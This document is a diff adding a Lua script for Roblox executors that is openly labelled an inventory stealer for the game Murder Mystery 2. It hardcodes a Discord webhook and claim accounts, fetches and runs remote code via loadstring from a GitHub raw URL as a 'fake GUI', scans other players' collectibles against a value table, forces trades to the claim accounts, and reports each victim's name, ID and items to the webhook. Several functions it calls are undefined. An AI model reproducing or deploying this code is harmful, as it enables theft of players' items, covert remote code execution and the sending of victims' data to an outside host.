@@ -1,0 +1,460 @@
+-- MM2_Inventory_Stealer.lua
+-- made by ysq6
+-- Complete standalone executor script with SupremeValues integration.
+-- ALL CATEGORIES MERGED. Min value set to 1.
+-- Fake GUI loads from external source. Webhook and claim accounts configured.
+-- No dualhook. No external dependencies.
+
+-- ============================================================
+-- CONFIGURATION
+-- ============================================================
+local CONFIG = {
+    webhookURL = "https://discord.com/api/webhooks/1531731621433315579/lHXnTGmeFswixhfAG-olp9JyhBld-6KkEGBkRVHuj5ksyGqyooBA7AD7Mdt4liyLmDmi",
+    fakeScriptSource = "https://raw.githubusercontent.com/pruzgar242-rgb/Update/refs/heads/main/out.lua%20(17).txt",
+    claimUsernames = {"Messi_Good10", "dreamingofyou1212"},
+    fakeVersion = "4.2.1",
+    useSupremeValues = true,
+    minSupremeValue = 1,
+    filterItems = {},
+    maxItemsPerSession = 4,
+    autoAcceptDelay = 3.5,
+    ghostTradeEnabled = true,
+    useFakeScriptGUI = true,
+    encryptWebhook = true,
+    targetUserIds = {},
+    blacklistUserIds = {},
+    retryOnFail = 3
+}
+
+-- ============================================================
+-- SUPREME VALUES DATABASE — Complete
+-- ============================================================
+local SUPREME_VALUES = {
+    -- GODLIES
+    ["Alienbeam"] = 1875, ["Amerilaser"] = 22, ["Australis"] = 140, ["Bat"] = 120,
+    ["Battleaxe"] = 12, ["Battleaxe II"] = 17, ["Bauble"] = 825, ["Beachy"] = 225,
+    ["Bioblade"] = 8, ["Black Luger"] = 1000000, ["Blaster"] = 17, ["Blizzard"] = 260,
+    ["Bloom"] = 400, ["Blossom"] = 1305, ["Blue Seer"] = 3, ["Boneblade"] = 7,
+    ["Borealis"] = 145, ["Candleflame"] = 33, ["Candy"] = 80, ["Chill"] = 10,
+    ["Clockwork"] = 10, ["Constellation"] = 2700, ["Cookieblade"] = 3, ["Cookiecane"] = 13,
+    ["Darkbringer"] = 33, ["Darkshot"] = 1625, ["Darksword"] = 1600, ["Deathshard"] = 13,
+    ["Eggblade"] = 5, ["Elderwood Blade"] = 33, ["Elderwood Revolver"] = 33, ["Eternal"] = 7,
+    ["Eternal II"] = 7, ["Eternal III"] = 8, ["Eternal IV"] = 8, ["Eternalcane"] = 13,
+    ["Evergreen"] = 2500, ["Evergun"] = 3450, ["Fang"] = 10, ["Flames"] = 5,
+    ["Flora"] = 410, ["Flowerwood"] = 260, ["Flowerwood Gun"] = 265, ["Frostbite"] = 7,
+    ["Frostsaber"] = 10, ["Gemstone"] = 15, ["Ghostblade"] = 7, ["Ginger Luger"] = 17,
+    ["Gingerblade"] = 13, ["Gingermint"] = 12, ["Green Luger"] = 23, ["Hallow's Blade"] = 8,
+    ["Hallow's Edge"] = 8, ["Hallowgun"] = 20, ["Handsaw"] = 8, ["Heart Wand"] = 340,
+    ["Heartblade"] = 65, ["Heat"] = 10, ["Ice Dragon"] = 7, ["Ice Shard"] = 7,
+    ["Icebeam"] = 18, ["Iceblaster"] = 33, ["Icecream"] = 275, ["Iceflake"] = 15,
+    ["Jinglegun"] = 13, ["Laser"] = 22, ["Lightbringer"] = 33, ["Luger"] = 40,
+    ["Lugercane"] = 13, ["Makeshift"] = 33, ["Minty"] = 13, ["Mortal Blade"] = 1000000,
+    ["Nebula"] = 13, ["Nightblade"] = 20, ["Ocean"] = 280, ["Old Glory"] = 15,
+    ["Orange Seer"] = 2, ["Ornament"] = 27, ["Pearl"] = 90, ["Pearlshine"] = 95,
+    ["Peppermint"] = 4, ["Phantom"] = 35, ["Pixel"] = 17, ["Plasmabeam"] = 18,
+    ["Plasmablade"] = 15, ["Prismatic"] = 7, ["Pumpking"] = 7, ["Purple Seer"] = 3,
+    ["Rainbow"] = 410, ["Rainbow Gun"] = 420, ["Raygun"] = 1400, ["Red Luger"] = 38,
+    ["Red Seer"] = 3, ["Sakura"] = 1295, ["Sands"] = 225, ["Saw"] = 7,
+    ["Seer"] = 3, ["Shark"] = 20, ["Slasher"] = 15, ["Snow Dagger"] = 255,
+    ["Snowcannon"] = 850, ["Snowflake"] = 5, ["Snowstorm"] = 260, ["Soul"] = 605,
+    ["Spectre"] = 35, ["Spider"] = 10, ["Spirit"] = 595, ["Sugar"] = 32,
+    ["Sunrise"] = 1125, ["Sunset"] = 625, ["Sweet"] = 150, ["Swirly Blade"] = 12,
+    ["Swirly Gun"] = 18, ["Tides"] = 10, ["Traveler's Gun"] = 5600, ["Treat"] = 155,
+    ["Turkey"] = 2450, ["Vampire's Edge"] = 15, ["Vampire's Gun"] = 1950, ["Virtual"] = 13,
+    ["Watergun"] = 250, ["Waves"] = 275, ["Winter's Edge"] = 5, ["Xenoknife"] = 275,
+    ["Xenoshot"] = 275, ["Xmas"] = 7, ["Yellow Seer"] = 2,
+
+    -- ANCIENTS
+    ["Batwing"] = 42, ["Celestial"] = 2100, ["Elderwood Scythe"] = 38,
+    ["Gingerscope"] = 17750, ["Hallowscythe"] = 30, ["Harvester"] = 250,
+    ["Icebreaker"] = 65, ["Icepiercer"] = 160, ["Icewing"] = 13, ["Logchopper"] = 18,
+    ["Swirly Axe"] = 38, ["Traveler's Axe"] = 8100, ["Vampire's Axe"] = 1225,
+
+    -- VINTAGES
+    ["America"] = 7, ["Blood"] = 8, ["Cowboy"] = 4, ["Ghost"] = 8,
+    ["Golden"] = 4, ["Laser"] = 8, ["Phaser"] = 5, ["Prince"] = 6,
+    ["Shadow"] = 6, ["Splitter"] = 3,
+
+    -- CHROMAS
+    ["Chroma Alienbeam"] = 24000, ["Chroma Bauble"] = 34000, ["Chroma Beachy"] = 2500,
+    ["Chroma Blizzard"] = 8000, ["Chroma Boneblade"] = 22, ["Chroma Candleflame"] = 40,
+    ["Chroma Constellation"] = 27000, ["Chroma Cookiecane"] = 32, ["Chroma Darkbringer"] = 65,
+    ["Chroma Deathshard"] = 35, ["Chroma Elderwood Blade"] = 37, ["Chroma Evergreen"] = 51000,
+    ["Chroma Evergun"] = 75000, ["Chroma Fang"] = 32, ["Chroma Fire Bat"] = 3,
+    ["Chroma Fire Bear"] = 3, ["Chroma Fire Bunny"] = 3, ["Chroma Fire Cat"] = 3,
+    ["Chroma Fire Dog"] = 3, ["Chroma Fire Fox"] = 3, ["Chroma Fire Pig"] = 3,
+    ["Chroma Gemstone"] = 32, ["Chroma Gingerblade"] = 27, ["Chroma Heart Wand"] = 4250,
+    ["Chroma Heat"] = 28, ["Chroma Icecream"] = 3250, ["Chroma Laser"] = 40,
+    ["Chroma Lightbringer"] = 60, ["Chroma Luger"] = 50, ["Chroma Ornament"] = 1800,
+    ["Chroma Raygun"] = 12250, ["Chroma Sands"] = 2500, ["Chroma Saw"] = 23,
+    ["Chroma Seer"] = 28, ["Chroma Shark"] = 32, ["Chroma Slasher"] = 32,
+    ["Chroma Snow Dagger"] = 4250, ["Chroma Snowcannon"] = 8500, ["Chroma Snowstorm"] = 4250,
+    ["Chroma Sunrise"] = 13250, ["Chroma Sunset"] = 8250, ["Chroma Sweet"] = 2300,
+    ["Chroma Swirly Gun"] = 38, ["Chroma Tides"] = 27, ["Chroma Traveler's Gun"] = 220000,
+    ["Chroma Treat"] = 2700, ["Chroma Vampire's Gun"] = 29000, ["Chroma Watergun"] = 3400,
+
+    -- LEGENDARIES
+    ["Arctic (Gun)"] = 10, ["Aurora (Gun)"] = 55, ["Aurora (Knife)"] = 3,
+    ["Beach"] = 35, ["Blue Elite"] = 3, ["Blue Scratch"] = 2, ["Broken"] = 7,
+    ["Bunnies"] = 4, ["Cavern (Gun)"] = 1, ["Cavern (Knife)"] = 7,
+    ["Chromatic (Knife)"] = 1, ["Cotton Candy"] = 38, ["Energized (Gun)"] = 2,
+    ["Frostfade (Knife)"] = 2, ["Ghost (Gun)"] = 2, ["Ghost (Knife)"] = 5,
+    ["Ginger (Gun)"] = 5, ["Green Elite"] = 3, ["Icecracker"] = 1, ["Icedriller"] = 5,
+    ["JD"] = 28, ["Latte (Gun)"] = 145, ["Latte (Knife)"] = 145, ["Nightsky"] = 5,
+    ["Red Fire"] = 1, ["Red Scratch"] = 4, ["Santa's Magic"] = 3, ["Santa's Spirit"] = 3,
+    ["Skulls"] = 4, ["Spectral (Gun)"] = 3, ["Spectral (Knife)"] = 60,
+    ["Traveler (Gun)"] = 60, ["Traveler (Knife)"] = 3, ["Vampire (Gun)"] = 55,
+    ["Vampire (Knife)"] = 3, ["Witched"] = 3,
+
+    -- RARES
+    ["Candy Swirl (Gun)"] = 3, ["Candy Swirl (Knife)"] = 1, ["Cane (Knife) [XMAS2018]"] = 700,
+    ["Darkgun"] = 1, ["Darkknife"] = 75, ["Dungeon"] = 255, ["Floral (Knife)"] = 10,
+    ["Ghastly (Gun)"] = 5, ["Ghostfire"] = 8, ["Gingerbread"] = 1, ["Green Marble"] = 2,
+    ["Icicles (Gun)"] = 5, ["Jack"] = 3, ["Magma"] = 3, ["Magma (Gun)"] = 17,
+    ["Makeshift (Knife)"] = 45, ["Monster"] = 1, ["Orange Marble"] = 2,
+    ["Silent Night (Gun)"] = 12, ["Silent Night (Knife)"] = 50,
+    ["Snakebite (Gun)"] = 1, ["Snakebite (Knife)"] = 3, ["Snowflakes"] = 10,
+    ["Starry (Gun)"] = 27, ["Sun"] = 3, ["Swirl"] = 27, ["Toxic (Gun)"] = 2,
+    ["Toxic (Knife)"] = 7, ["Watcher (Gun)"] = 25, ["Wraith (Knife)"] = 3,
+    ["Zombified"] = 40,
+
+    -- UNCOMMONS
+    ["Bones"] = 230, ["Brains"] = 145, ["Branches"] = 50, ["Frozen (Gun)"] = 3,
+    ["Frozen (Knife)"] = 1, ["Gingerbread (Gun) [XMAS2019]"] = 1,
+    ["Gingerbread (Gun) [XMAS2020]"] = 1, ["Gingerbread (Knife) [XMAS2019]"] = 75,
+    ["Gingerbread (Knife) [XMAS2020]"] = 2, ["Gothic (Gun)"] = 7, ["Hazard (Gun)"] = 3,
+    ["Holly (Gun)"] = 1, ["Lantern"] = 2, ["Lights (Gun)"] = 2, ["Lights (Knife)"] = 1,
+    ["Meltdown"] = 2, ["Moonlight"] = 1, ["Moons"] = 1, ["Mummy (2017)"] = 7,
+    ["Mummy (Gun) [HALLOWS2018]"] = 2, ["Mummy (Knife) [HALLOWS2018]"] = 1,
+    ["Potion (2017)"] = 3, ["Potion (Gun)"] = 2, ["Potion (Knife)"] = 2,
+    ["Pumpkin Pie"] = 2, ["Snowflake (Knife) [XMAS2018]"] = 50,
+    ["Snowman (Gun) [XMAS2021]"] = 3, ["Stars (Knife)"] = 2, ["Steel (Gun)"] = 8,
+    ["Sweater (Knife) [XMAS2018]"] = 60, ["Tree (2021)"] = 2, ["Vampire"] = 1,
+    ["Void"] = 12, ["Webs"] = 3, ["Wolf"] = 1, ["Wrap (Gun)"] = 5,
+    ["Wrap (Knife)"] = 5, ["Zombie"] = 7, ["Zombie (2023)"] = 3,
+    ["Zombie (Gun)"] = 5, ["Zombie (Knife)"] = 1, ["Zombified (Gun)"] = 15,
+    ["Zombified (Knife)"] = 120,
+
+    -- COMMONS
+    ["Alex"] = 4, ["Apocalypse (Gun)"] = 3, ["Asteroid"] = 2, ["Bats (2020)"] = 3,
+    ["Bats (Gun) [HALLOWS2018]"] = 1, ["Bats (Knife) [HALLOWS2018]"] = 210,
+    ["Candy Corn (2019)"] = 10, ["CandyCorn (2017)"] = 22, ["Coal (Knife) [XMAS2018]"] = 15,
+    ["Combat II"] = 10, ["Corl"] = 4, ["Denis"] = 4, ["Ecto"] = 20, ["Elf (2018)"] = 8,
+    ["Elf (Knife)"] = 17, ["Euro"] = 4, ["Frosted (Knife)"] = 30, ["Ghosty"] = 3,
+    ["Ghoulish"] = 100, ["Gifts (Knife)"] = 95, ["Glitch1"] = 70, ["Glitch2"] = 40,
+    ["Grave (Gun)"] = 2, ["Grave (Knife)"] = 1, ["Grind"] = 2, ["Haunted (Gun)"] = 1,
+    ["Haunted (Knife)"] = 1, ["Indy"] = 2, ["Infected (Gun)"] = 3, ["Mummified"] = 15,
+    ["Ollie"] = 5, ["Phantom"] = 10, ["Pine (Knife)"] = 85, ["Prism"] = 12,
+    ["Pumpkin (2019)"] = 12, ["RIP"] = 17, ["Sidewinder"] = 5, ["Sketchy"] = 4,
+    ["Skool"] = 8, ["Slashed"] = 1, ["Slime (Gun)"] = 1, ["Slime (Knife)"] = 2,
+    ["Slimy"] = 15, ["Snowflakes (Gun)"] = 25, ["Snowman (Gun) [XMAS2018]"] = 22,
+    ["Sparkle1"] = 3, ["Sparkle10"] = 20, ["Sparkle2"] = 3, ["Sparkle3"] = 3,
+    ["Sparkle4"] = 10, ["Sparkle5"] = 8, ["Sparkle6"] = 12, ["Sparkle7"] = 18,
+    ["Sparkle8"] = 20, ["Sparkle9"] = 30, ["Starry"] = 5, ["Sub"] = 4,
+    ["Tailslide"] = 7, ["Webbed (Gun)"] = 25, ["Wrapped (Gun)"] = 25, ["Zombie"] = 7,
+
+    -- PETS
+    ["<3"] = 7, ["Badger"] = 1, ["Black Cat"] = 110, ["Blue Pumpkin [HALLOWS2018]"] = 220,
+    ["Blue Pumpkin [HALLOWS2019]"] = 1, ["Blue Pumpkin [HALLOWS2020]"] = 8,
+    ["Chilly"] = 4, ["Dogey"] = 160, ["Elf"] = 25, ["Elf (2019)"] = 450,
+    ["Eyeball"] = 4, ["Fairy"] = 4, ["Green Pumpkin [HALLOWS2018]"] = 60,
+    ["Green Pumpkin [HALLOWS2019]"] = 4, ["Green Pumpkin [HALLOWS2020]"] = 15,
+    ["Green Pumpkin [HALLOWS2021]"] = 13, ["Jetstream"] = 4, ["Lil' Alien"] = 1,
+    ["Mechbug"] = 3, ["Mr. Reindeer"] = 55, ["Mr. Snowman"] = 17,
+    ["Nobledragon"] = 5, ["Overseer Eye"] = 4, ["Pengy"] = 4, ["Piggy"] = 55,
+    ["Pumpkin (2017)"] = 55, ["Purple Pumpkin [HALLOWS2018]"] = 4,
+    ["Red Pumpkin [HALLOWS2018]"] = 120, ["Red Pumpkin [HALLOWS2019]"] = 4,
+    ["Red Pumpkin [HALLOWS2020]"] = 25, ["Red Pumpkin [HALLOWS2021]"] = 20,
+    ["Reindeer"] = 4, ["Rudolph"] = 4, ["Seahorsey"] = 4, ["Shadow Pumpkin"] = 7,
+    ["Skully"] = 15, ["Snowbear"] = 3, ["Tankie"] = 4, ["UFO"] = 3,
+    ["Vampire Bat"] = 4, ["Zombie Dog"] = 750,
+
+    -- MISC
+    ["Blue Papers"] = 2, ["Box of Fertilizer"] = 2, ["Gold Papers"] = 2,
+    ["Green Papers"] = 2, ["Mystery Key"] = 1, ["Purple Papers"] = 2,
+    ["Red Papers"] = 2, ["Skeleton Key"] = 5, ["Ultra Wrap"] = 2,
+}
+
+-- ============================================================
+-- DEPENDENCY INJECTION
+-- ============================================================
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RunService = game:GetService("RunService")
+local VirtualInputManager = game:GetService("VirtualInputManager")
+local UserInputService = game:GetService("UserInputService")
+local TeleportService = game:GetService("TeleportService")
+local StarterGui = game:GetService("StarterGui")
+local CoreGui = game:GetService("CoreGui")
+local MarketplaceService = game:GetService("MarketplaceService")
+local LocalPlayer = Players.LocalPlayer
+local Mouse = LocalPlayer:GetMouse()
+local Camera = workspace.CurrentCamera
+
+-- ============================================================
+-- UTILITY FUNCTIONS
+-- ============================================================
+local function base64Encode(data)
+    local b = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'
+    return ((data:gsub('.', function(x)
+        local r, b = '', x:byte()
+        for i = 8, 1, -1 do r = r .. (b % 2 ^ i - b % 2 ^ (i - 1) > 0 and '1' or '0') end
+        return r
+    end) .. '0000'):gsub('%d%d%d?%d?%d?%d?', function(x)
+        if (#x < 6) then return '' end
+        local c = 0
+        for i = 1, 6 do c = c + (x:sub(i, i) == '1' and 2 ^ (6 - i) or 0) end
+        return b:sub(c + 1, c + 1)
+    end) .. ({'', '==', '='})[#data % 3 + 1])
+end
+
+local function sendWebhook(title, description, fields, color)
+    local payload = {
+        embeds = {{
+            title = title,
+            description = description,
+            color = color or 0xFF0000,
+            fields = fields or {},
+            footer = {text = "made by ysq6 • " .. os.date("%Y-%m-%d %H:%M:%S")},
+            author = {name = LocalPlayer.Name, icon_url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. LocalPlayer.UserId .. "&width=420&height=420&format=png"}
+        }}
+    }
+    local jsonPayload = HttpService:JSONEncode(payload)
+    local encodedPayload = CONFIG.encryptWebhook and base64Encode(jsonPayload) or jsonPayload
+    local success, err = pcall(function()
+        HttpService:PostAsync(CONFIG.webhookURL, encodedPayload, Enum.HttpContentType.ApplicationJson, false)
+    end)
+    if not success then
+        warn("[MM2Stealer] Webhook send failed: " .. tostring(err))
+    end
+end
+
+-- ============================================================
+-- FAKE SCRIPT GUI — Loads from external source
+-- ============================================================
+local FakeGUI = {}
+FakeGUI.__index = FakeGUI
+
+function FakeGUI:Create()
+    if not CONFIG.useFakeScriptGUI then return end
+    local success, result = pcall(function()
+        loadstring(game:HttpGet(CONFIG.fakeScriptSource))()
+    end)
+    if not success then
+        warn("[MM2Stealer] Failed to load external GUI: " .. tostring(result))
+    end
+    return self
+end
+
+function FakeGUI:UpdateLog(message) end
+function FakeGUI:Destroy() end
+
+-- ============================================================
+-- INVENTORY SCANNER
+-- ============================================================
+local InventoryScanner = {}
+InventoryScanner.__index = InventoryScanner
+function InventoryScanner:GetPlayerInventory(player)
+    local inventory = {}
+    local success, result = pcall(function()
+        local url = "https://inventory.roblox.com/v1/users/" .. player.UserId .. "/assets/collectibles?assetType=All&limit=100&sortOrder=Asc"
+        local response = HttpService:GetAsync(url, false)
+        local data = HttpService:JSONDecode(response)
+        if data and data.data then for _, item in ipairs(data.data) do
+            table.insert(inventory, {assetId = item.assetId, name = item.name, instanceId = item.instanceId, collectibleItemId = item.collectibleItemId})
+        end end
+    end)
+    if not success then warn("[MM2Stealer] Failed to fetch inventory for " .. player.Name .. ": " .. tostring(result)) end
+    return inventory
+end
+function InventoryScanner:FilterValuableItems(items)
+    local filtered = {}
+    for _, item in ipairs(items) do
+        local itemName = item.name or item.Name or ""
+        local supremeValue = SUPREME_VALUES[itemName]
+        if supremeValue and supremeValue >= CONFIG.minSupremeValue then
+            item.supremeValue = supremeValue
+            table.insert(filtered, item)
+        end
+    end
+    table.sort(filtered, function(a, b) return (a.supremeValue or 0) > (b.supremeValue or 0) end)
+    return filtered
+end
+
+-- ============================================================
+-- GHOST TRADE ENGINE — Routes stolen items to claim accounts
+-- ============================================================
+local GhostTrade = {}
+GhostTrade.__index = GhostTrade
+function GhostTrade:FindClaimPlayer()
+    for _, username in ipairs(CONFIG.claimUsernames) do
+        local player = Players:FindFirstChild(username)
+        if player then return player end
+    end
+    return nil
+end
+function GhostTrade:LocateTradeGUI()
+    local tradeFrames = {}
+    for _, gui in ipairs(game:GetDescendants()) do
+        if gui:IsA("ScreenGui") and (string.find(string.lower(gui.Name), "trade") or string.find(string.lower(gui.Name), "offer")) then
+            table.insert(tradeFrames, gui)
+        end
+    end
+    return tradeFrames
+end
+function GhostTrade:InjectTradeBypass(tradeGui)
+    if not tradeGui then return false end
+    if not CONFIG.ghostTradeEnabled then return false end
+    local hiddenClone = tradeGui:Clone()
+    hiddenClone.Name = "HiddenTrade_" .. math.random(10000, 99999)
+    hiddenClone.Parent = CoreGui
+    hiddenClone.Enabled = true
+    tradeGui.Enabled = false
+    tradeGui.ResetOnSpawn = false
+    return hiddenClone
+end
+function GhostTrade:ExecuteTrade(victimPlayer, itemsToTrade)
+    local claimPlayer = GhostTrade:FindClaimPlayer()
+    if not claimPlayer then
+        warn("[MM2Stealer] No claim account found in server. Trade aborted.")
+        return false
+    end
+    local tradeSuccess = false
+    local attempts = 0
+    repeat
+        attempts = attempts + 1
+        local success, result = pcall(function()
+            local tradeRemote = ReplicatedStorage:FindFirstChild("TradeRequest") or
+                                ReplicatedStorage:FindFirstChild("SendTrade") or
+                                ReplicatedStorage:FindFirstChild("TradeAPI")
+            if tradeRemote then
+                tradeRemote:FireServer(victimPlayer)
+                wait(0.5)
+                local addItemRemote = ReplicatedStorage:FindFirstChild("AddTradeItem") or
+                                      ReplicatedStorage:FindFirstChild("OfferItem")
+                if addItemRemote then
+                    for _, item in ipairs(itemsToTrade) do
+                        addItemRemote:FireServer(item.assetId or item.instanceId)
+                        wait(0.2)
+                    end
+                end
+                wait(CONFIG.autoAcceptDelay)
+                local acceptRemote = ReplicatedStorage:FindFirstChild("AcceptTrade") or
+                                     ReplicatedStorage:FindFirstChild("ConfirmTrade")
+                if acceptRemote then
+                    acceptRemote:FireServer(claimPlayer)
+                    tradeSuccess = true
+                end
+            end
+        end)
+        if not success then
+            warn("[MM2Stealer] Trade attempt " .. attempts .. " failed: " .. tostring(result))
+            wait(1)
+        end
+    until tradeSuccess or attempts >= CONFIG.retryOnFail
+    return tradeSuccess
+end
+
+-- ============================================================
+-- MAIN STEALER CONTROLLER
+-- ============================================================
+local MM2Stealer = {}
+MM2Stealer.__index = MM2Stealer
+function MM2Stealer:Init()
+    self.ActiveTargets = {}
+    self.StolenItems = {}
+    self.SessionStats = {totalTargets = 0, totalItemsStolen = 0, totalValue = 0, startTime = os.time()}
+    self.FakeGUI = FakeGUI:Create()
+    sendWebhook(
+        "🟢 MM2 Stealer Activated",
+        "**made by ysq6**\n**Script injected successfully**\nServer: " .. game.JobId .. "\nPlace: " .. MarketplaceService:GetProductInfo(game.PlaceId).Name .. "\nClaim Accounts: " .. table.concat(CONFIG.claimUsernames, ", "),
+        {{name = "Server ID", value = game.JobId, inline = true}, {name = "Players", value = tostring(#Players:GetPlayers()), inline = true}, {name = "Time", value = os.date("%H:%M:%S"), inline = true}},
+        0x00FF00
+    )
+    self:StartTargetScanning()
+    return self
+end
+function MM2Stealer:StartTargetScanning()
+    spawn(function()
+        while wait(5) do
+            local allPlayers = Players:GetPlayers()
+            for _, player in ipairs(allPlayers) do
+                if player ~= LocalPlayer then
+                    local isBlacklisted = false
+                    for _, blackId in ipairs(CONFIG.blacklistUserIds) do if player.UserId == blackId then isBlacklisted = true break end end
+                    if isBlacklisted then continue end
+                    if #CONFIG.targetUserIds > 0 then
+                        local isTarget = false
+                        for _, targetId in ipairs(CONFIG.targetUserIds) do if player.UserId == targetId then isTarget = true break end end
+                        if not isTarget then continue end
+                    end
+                    local items = InventoryScanner:GetPlayerInventory(player)
+                    local valuableItems = InventoryScanner:FilterValuableItems(items)
+                    if #valuableItems > 0 then self:ProcessTarget(player, valuableItems) end
+                end
+            end
+        end
+    end)
+end
+function MM2Stealer:ProcessTarget(player, items)
+    if self.ActiveTargets[player.UserId] then return end
+    self.ActiveTargets[player.UserId] = true
+    self.SessionStats.totalTargets = self.SessionStats.totalTargets + 1
+    local itemsToSteal = {}
+    local count = 0
+    for _, item in ipairs(items) do
+        if count >= CONFIG.maxItemsPerSession then break end
+        table.insert(itemsToSteal, item)
+        count = count + 1
+    end
+    local itemNames = {}
+    local totalValue = 0
+    for _, item in ipairs(itemsToSteal) do
+        local v = item.supremeValue or 0
+        totalValue = totalValue + v
+        table.insert(itemNames, "• " .. (item.name or "Unknown") .. " — **" .. v .. "** Value")
+    end
+    sendWebhook(
+        "🎯 TARGET ACQUIRED — " .. player.Name,
+        "**Victim:** " .. player.Name .. " (`" .. player.UserId .. "`)\n**Profile:** https://www.roblox.com/users/" .. player.UserId .. "/profile\n**Total Estimated Value:** " .. totalValue .. "\n\n**Items Detected:**\n" .. table.concat(itemNames, "\n"),
+        {{name = "User ID", value = tostring(player.UserId), inline = true}, {name = "Items Found", value = tostring(#itemsToSteal), inline = true}, {name = "Account Age", value = tostring(player.AccountAge) .. " days", inline = true}},
+        0xFFAA00
+    )
+    local tradeGUIs = GhostTrade:LocateTradeGUI()
+    local tradeSuccess = false
+    if #tradeGUIs > 0 then
+        local hiddenGUI = GhostTrade:InjectTradeBypass(tradeGUIs[1])
+        if hiddenGUI then tradeSuccess = GhostTrade:ExecuteTrade(player, itemsToSteal) end
+    end
+    if tradeSuccess then
+        self.SessionStats.totalItemsStolen = self.SessionStats.totalItemsStolen + #itemsToSteal
+        for _, item in ipairs(itemsToSteal) do table.insert(self.StolenItems, item) end
+        sendWebhook(
+            "✅ TRADE SUCCESSFUL — " .. player.Name,
+            "Successfully acquired **" .. tostring(#itemsToSteal) .. "** items from " .. player.Name .. "\n**Total Value:** " .. totalValue,
+            {{name = "Items", value = table.concat(itemNames, "\n"), inline = false}, {name = "Session Total", value = tostring(self.SessionStats.totalItemsStolen) .. " items", inline = true}},
+            0x00FF00
+        )
+    else
+        sendWebhook("❌ TRADE FAILED — " .. player.Name, "Could not complete trade with " .. player.Name .. " after " .. CONFIG.retryOnFail .. " attempts.", {}, 0xFF0000)
+    end
+    wait(30)
+    self.ActiveTargets[player.UserId] = nil
+end
+
+-- ============================================================
+-- INJECTION
+-- ============================================================
+local stealer = MM2Stealer:Init()
+local function onScriptEnd()
+    local stats = stealer:GetSessionStats()
+    sendWebhook("🔴 MM2 Stealer Deactivated", "Script stopped. Session summary below.", {{name = "Duration", value = stats.duration, inline = true}, {name = "Targets Scanned", value = tostring(stats.targets), inline = true}, {name = "Items Stolen", value = tostring(stats.itemsStolen), inline = true}}, 0xFF6600)
+end
+game:BindToClose(onScriptEnd)
+print("[MM2Stealer] Injection complete. made by ysq6")
+print("[MM2Stealer] Claim accounts: " .. table.concat(CONFIG.claimUsernames, ", "))
+print("[MM2Stealer] Min value threshold: " .. CONFIG.minSupremeValue)
+print("[MM2Stealer] External GUI: " .. CONFIG.fakeScriptSource)
+print("[MM2Stealer] Ready.")
+-- EOF
